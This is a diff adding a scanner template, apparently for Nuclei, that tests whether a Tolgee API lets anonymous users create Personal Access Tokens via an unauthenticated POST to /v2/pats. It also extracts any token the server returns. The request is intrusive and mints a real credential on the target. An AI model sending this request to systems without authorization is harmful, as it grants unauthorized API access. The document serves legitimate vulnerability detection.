@@ -1,0 +1,48 @@
+id: tolgee-api-anonymous
+name: Tolgee API - Misconfiguration Anonymous Access
+author: matejsmycka
+severity: medium
+description: The Tolgee API exposes the `/v2/pats` endpoint without requiring authentication, allowing attackers to create Personal Access Tokens (PATs). These tokens can then be leveraged to interact with the API and gain elevated privileges.
+tags:
+- api
+- tolgee
+- misconfig
+- intrusive
+- vuln
+- nuclei
+references:
+- https://docs.tolgee.io/api
+info:
+  imported-from: nuclei
+variables:
+  randstr: xBOSeR4Jcda2b2YR
+  string: xboser4jcda2b2yr
+requests:
+- raw:
+  - 'POST /v2/pats HTTP/1.1
+
+    Host: {{Host}}
+
+    Accept-Encoding: gzip
+
+
+    {"description":"xboser4jcda2b2yr"}'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '{"token":'
+    - '"createdAt"'
+  - type: dsl
+    dsl:
+    - contains(content_type, "application/hal+json")
+  - type: status
+    status:
+    - 201
+  extractors:
+  - type: regex
+    group: 0
+    regex:
+    - (?-ms:"token"\s*:\s*"([^"]+)")
